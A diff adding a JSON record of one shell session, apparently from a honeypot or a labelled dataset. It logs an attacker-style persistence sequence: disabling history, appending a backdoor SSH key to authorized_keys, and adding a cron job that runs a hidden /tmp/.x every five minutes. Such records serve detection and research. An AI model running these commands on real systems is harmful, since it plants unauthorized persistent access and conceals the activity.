@@ -1,0 +1,65 @@
+{
+ "session_id": "exec-testuser-192.168.56.20-57156-9295",
+ "user": "testuser",
+ "src_ip": "192.168.56.20",
+ "src_port": 57156,
+ "started_epoch": 1795726267.867249,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "export HISTFILE=/dev/null",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": 0.008034467697143555,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "cd ~ && mkdir -p .ssh && chmod 700 .ssh",
+   "t_start": 1.0307745933532715,
+   "t_enter": 1.0307745933532715,
+   "output_end": 1.0440669059753418,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "echo \"ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQSKYNETFAKEKEY mdrfckr\" >> .ssh/authorized_keys",
+   "t_start": 1.2914178371429443,
+   "t_enter": 1.2914178371429443,
+   "output_end": 1.3008263111114502,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "chmod 600 .ssh/authorized_keys",
+   "t_start": 1.635136604309082,
+   "t_enter": 1.635136604309082,
+   "output_end": 1.649592399597168,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "(crontab -l 2>/dev/null; echo \"*/5 * * * * /tmp/.x >/dev/null 2>&1\") | crontab -",
+   "t_start": 2.0313382148742676,
+   "t_enter": 2.0313382148742676,
+   "output_end": 2.0469820499420166,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "crontab -l",
+   "t_start": 2.3078205585479736,
+   "t_enter": 2.3078205585479736,
+   "output_end": 2.31904673576355,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "script"
+}
